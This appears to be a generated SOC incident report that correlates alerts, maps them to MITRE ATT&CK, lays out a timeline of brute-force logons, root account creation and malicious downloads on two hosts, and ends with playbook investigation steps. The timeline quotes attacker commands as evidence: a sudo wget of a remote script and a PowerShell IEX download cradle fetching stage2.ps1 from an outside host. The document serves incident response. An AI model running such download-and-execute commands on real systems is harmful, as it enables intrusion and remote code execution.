@@ -1,0 +1,171 @@
+====================================================================================================
+SOC ANALYST COPILOT - INCIDENT INVESTIGATION REPORT
+Generated: 2026-12-03 16:55:25 UTC
+====================================================================================================
+
+INCIDENT OVERVIEW
+-----------------
+Incident ID : INC-F62262E9DE
+Title       : Repeated failed logins followed by a successful logon from the same source
+  (198.51.100.23)
+Severity    : CRITICAL
+Status      : open
+First seen  : 2026-11-28T08:15:02+00:00
+Last seen   : 2026-11-28T09:12:03+00:00
+Hosts       : WS-FIN-01.corp.example, web01
+Users       : admin, deploy, jsmith, svc_backup2, sysupdate
+Source IPs  : 198.51.100.23, 203.0.113.45, 203.0.113.80
+
+13 related alert(s) (4 critical, 5 high, 4 medium) between 2026-11-28 08:15 and 2026-11-28 09:12
+  UTC. Hosts: WS-FIN-01.corp.example, web01; users: admin, deploy, jsmith, svc_backup2, sysupdate;
+  source IPs: 198.51.100.23, 203.0.113.45, 203.0.113.80. Observed tactic order: Credential Access ->
+  Defense Evasion / Initial Access -> Command and Control -> Privilege Escalation -> Persistence ->
+  Execution -> Defense Evasion.
+
+DETECTED PATTERNS (RULE-BASED)
+------------------------------
+- Repeated failed logins followed by a successful logon from the same source
+- Suspicious execution after a successful logon by the same entity
+- Account persistence after suspicious execution
+- Tool or payload download
+- Communication with infrastructure listed in threat intelligence
+- Activity spans 2 hosts
+
+ALERTS
+------
+- ALR-3C7570F50B76 [HIGH] AUTH-001 Possible password spraying from source IP 203.0.113.45 (8 events,
+  2026-11-28T08:15:02+00:00)
+- ALR-412B31DEB71F [HIGH] AUTH-002 Successful login for deploy after 8 failures from 203.0.113.45 (9
+  events, 2026-11-28T08:15:02+00:00)
+- ALR-B67E3BC93826 [HIGH] TI-001 Threat intel match: 203.0.113.45 on web01 (9 events,
+  2026-11-28T08:15:02+00:00)
+- ALR-9C322FD6864A [MEDIUM] EXEC-002 Risky sudo command by deploy on web01: file download with root
+  privileges (1 events, 2026-11-28T08:16:41+00:00)
+- ALR-D641D969FB1E [CRITICAL] TI-001 Threat intel match: 203.0.113.80 on web01 (1 events,
+  2026-11-28T08:16:41+00:00)
+- ALR-69B95D049304 [CRITICAL] PERS-001 New root-equivalent (UID 0) user 'sysupdate' created on web01
+  (1 events, 2026-11-28T08:17:30+00:00)
+- ALR-25CA644C856A [MEDIUM] AUTH-001 5 failed logins from source IP 198.51.100.23 (5 events,
+  2026-11-28T09:02:11+00:00)
+- ALR-2E3269102F02 [MEDIUM] TI-001 Threat intel match: 198.51.100.23 on WS-FIN-01.corp.example (6
+  events, 2026-11-28T09:02:11+00:00)
+- ALR-64684E990E13 [HIGH] AUTH-002 Successful login for jsmith after 5 failures from 198.51.100.23
+  (6 events, 2026-11-28T09:02:11+00:00)
+- ALR-47C4F529CD16 [HIGH] EXEC-001 Suspicious PowerShell on WS-FIN-01.corp.example (encoded_command,
+  hidden_or_bypass) (1 events, 2026-11-28T09:05:47+00:00)
+- ALR-853C6D3B63AE [CRITICAL] TI-001 Threat intel match: 203.0.113.80 on WS-FIN-01.corp.example (1
+  events, 2026-11-28T09:05:49+00:00)
+- ALR-C36973C43467 [CRITICAL] EXEC-001 Suspicious PowerShell on WS-FIN-01.corp.example (download,
+  dynamic_execution) (1 events, 2026-11-28T09:05:49+00:00)
+- ALR-D9DEC2E41DF2 [MEDIUM] PERS-001 A user account was created: svc_backup2 on WS-
+  FIN-01.corp.example (1 events, 2026-11-28T09:12:03+00:00)
+
+MITRE ATT&CK MAPPING
+--------------------
+- T1110 Brute Force (Credential Access) https://attack.mitre.org/techniques/T1110/
+- T1110.003 Password Spraying (Credential Access) https://attack.mitre.org/techniques/T1110/003/
+- T1078 Valid Accounts (Defense Evasion / Initial Access) https://attack.mitre.org/techniques/T1078/
+- T1071 Application Layer Protocol (Command and Control) https://attack.mitre.org/techniques/T1071/
+- T1548.003 Abuse Elevation Control Mechanism: Sudo (Privilege Escalation)
+  https://attack.mitre.org/techniques/T1548/003/
+- T1105 Ingress Tool Transfer (Command and Control) https://attack.mitre.org/techniques/T1105/
+- T1136.001 Create Account: Local Account (Persistence)
+  https://attack.mitre.org/techniques/T1136/001/
+- T1059.001 Command and Scripting Interpreter: PowerShell (Execution)
+  https://attack.mitre.org/techniques/T1059/001/
+- T1027 Obfuscated Files or Information (Defense Evasion) https://attack.mitre.org/techniques/T1027/
+
+OBSERVED TIMELINE
+-----------------
+  2026-11-28 08:14:55 [E1] web01 - -: Server listening on 0.0.0.0 port 22.
+* 2026-11-28 08:15:02 [E2] web01 admin 203.0.113.45: Invalid user admin from 203.0.113.45 port 52211
+* 2026-11-28 08:15:02 [E3] web01 admin 203.0.113.45: Failed password for invalid user admin from
+  203.0.113.45 port 52211 ssh2
+* 2026-11-28 08:15:05 [E4] web01 oracle 203.0.113.45: Failed password for invalid user oracle from
+  203.0.113.45 port 52219 ssh2
+* 2026-11-28 08:15:08 [E5] web01 root 203.0.113.45: Failed password for root from 203.0.113.45 port
+  52230 ssh2
+* 2026-11-28 08:15:11 [E6] web01 root 203.0.113.45: Failed password for root from 203.0.113.45 port
+  52241 ssh2
+* 2026-11-28 08:15:14 [E7] web01 root 203.0.113.45: Failed password for root from 203.0.113.45 port
+  52250 ssh2
+* 2026-11-28 08:15:17 [E8] web01 deploy 203.0.113.45: Failed password for deploy from 203.0.113.45
+  port 52263 ssh2
+* 2026-11-28 08:15:17 [E9] web01 deploy 203.0.113.45: error: maximum authentication attempts
+  exceeded for deploy from 203.0.113.45 port 52263 ssh2 [preauth]
+* 2026-11-28 08:15:20 [E10] web01 deploy 203.0.113.45: Accepted password for deploy from
+  203.0.113.45 port 52270 ssh2
+  2026-11-28 08:15:20 [E11] web01 deploy -: pam_unix(sshd:session): session opened for user
+  deploy(uid=1001) by (uid=0)
+* 2026-11-28 08:16:41 [E12] web01 deploy -: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ;
+  COMMAND=/usr/bin/wget http://203.0.113.80/x.sh -O /tmp/x.sh
+  2026-11-28 08:16:59 [E13] web01 deploy -: deploy : 3 incorrect password attempts ; TTY=pts/0 ;
+  PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash
+* 2026-11-28 08:17:30 [E14] web01 sysupdate -: new user: name=sysupdate, UID=0, GID=0, home=/root,
+  shell=/bin/bash, from=/dev/pts/0
+  2026-11-28 08:20:02 [E15] web01 root -: pam_unix(cron:session): session opened for user
+  root(uid=0) by (uid=0)
+  2026-11-28 08:20:02 [E16] web01 root -: pam_unix(cron:session): session closed for user root
+  2026-11-28 09:01:13 [E17] web01 alice 10.20.0.15: Accepted publickey for alice from 10.20.0.15
+  port 60122 ssh2: ED25519 SHA256:pQ1b8Zr0kT0mXc3sW1vY9nE6hJ2uA4fL7gD5iK8oP0s
+  2026-11-28 09:01:13 [E18] web01 alice -: pam_unix(sshd:session): session opened for user
+  alice(uid=1002) by (uid=0)
+* 2026-11-28 09:02:11 [E29] WS-FIN-01.corp.example jsmith 198.51.100.23: An account failed to log
+  on. Subject: Security ID: S-1-0-0 Account Name: - Account Domain: - Logon ID: 0x0 Logon Type: 3
+  Account For Which Logon Failed: Secu...
+* 2026-11-28 09:02:14 [E30] WS-FIN-01.corp.example jsmith 198.51.100.23: An account failed to log
+  on. Subject: Security ID: S-1-0-0 Account Name: - Account Domain: - Logon ID: 0x0 Logon Type: 3
+  Account For Which Logon Failed: Secu...
+* 2026-11-28 09:02:17 [E31] WS-FIN-01.corp.example jsmith 198.51.100.23: An account failed to log
+  on. Subject: Security ID: S-1-0-0 Account Name: - Account Domain: - Logon ID: 0x0 Logon Type: 3
+  Account For Which Logon Failed: Secu...
+* 2026-11-28 09:02:20 [E32] WS-FIN-01.corp.example administrator 198.51.100.23: An account failed to
+  log on. Subject: Security ID: S-1-0-0 Account Name: - Account Domain: - Logon ID: 0x0 Logon Type:
+  3 Account For Which Logon Failed: Secu...
+* 2026-11-28 09:02:23 [E33] WS-FIN-01.corp.example jsmith 198.51.100.23: An account failed to log
+  on. Subject: Security ID: S-1-0-0 Account Name: - Account Domain: - Logon ID: 0x0 Logon Type: 3
+  Account For Which Logon Failed: Secu...
+* 2026-11-28 09:02:31 [E34] WS-FIN-01.corp.example jsmith 198.51.100.23: An account was successfully
+  logged on. Subject: Security ID: S-1-0-0 Account Name: - Account Domain: - Logon ID: 0x0 Logon
+  Information: Logon Type: 3 Restric...
+  2026-11-28 09:02:32 [E35] WS-FIN-01.corp.example jsmith -: Special privileges assigned to new
+  logon. Subject: Security ID: S-1-5-21-3623811015-3361044348-30300820-1104 Account Name: jsmith
+  Account Domain: CORP Logon ...
+* 2026-11-28 09:05:47 [E36] WS-FIN-01.corp.example jsmith -: A new process has been created. Creator
+  Subject: Security ID: S-1-5-21-3623811015-3361044348-30300820-1104 Account Name: jsmith Account
+  Domain: CORP Logon ID...
+* 2026-11-28 09:05:49 [E37] WS-FIN-01.corp.example - -: Creating Scriptblock text (1 of 1): IEX
+  (New-Object Net.WebClient).DownloadString('http://203.0.113.80/stage2.ps1') ScriptBlock ID:
+  6d7c1a44-3f0e-4b8e-9a51-2...
+* 2026-11-28 09:12:03 [E38] WS-FIN-01.corp.example svc_backup2 -: A user account was created.
+  Subject: Security ID: S-1-5-21-3623811015-3361044348-30300820-1104 Account Name: jsmith Account
+  Domain: CORP Logon ID: 0x8A3F21 N...
+(* = event referenced by an alert; others are context events)
+
+PLAYBOOK INVESTIGATION STEPS (MITRE-BASED)
+------------------------------------------
+- Count failed and successful logons from the source IP across all hosts.
+- Check whether the targeted accounts exist and whether any were locked out.
+- Block or rate-limit the source IP if it is external and not expected.
+- List every account targeted by the source and reset any that later logged on.
+- Review the authentication policy (lockout thresholds, MFA) for exposed services.
+- Confirm with the account owner whether the logon was expected.
+- Review all activity of the account after the logon (processes, new accounts, access).
+- Reset the credentials and revoke sessions if the logon is not legitimate.
+- Review proxy, DNS and firewall logs for further communication with the indicator.
+- Review the full sudo command history of the user and the sudoers configuration.
+- Identify the downloaded file, its hash and where it was written.
+- Check network logs for other connections to the download source.
+- Verify the account creation against change tickets and the creator's role.
+- Check group memberships and the UID/privileges assigned to the new account.
+- Disable the account while the investigation is ongoing if it is unexpected.
+- Decode any encoded command and review the script block logs (Event ID 4104).
+- Identify the parent process and the user that launched PowerShell.
+- Search other hosts for the same command line or script hash.
+- Decode the obfuscated content offline and extract indicators (URLs, IPs, file names).
+
+NOTES
+-----
+- No AI investigation has been run for this incident.
+
+Detections and AI output are investigative aids and require analyst validation.
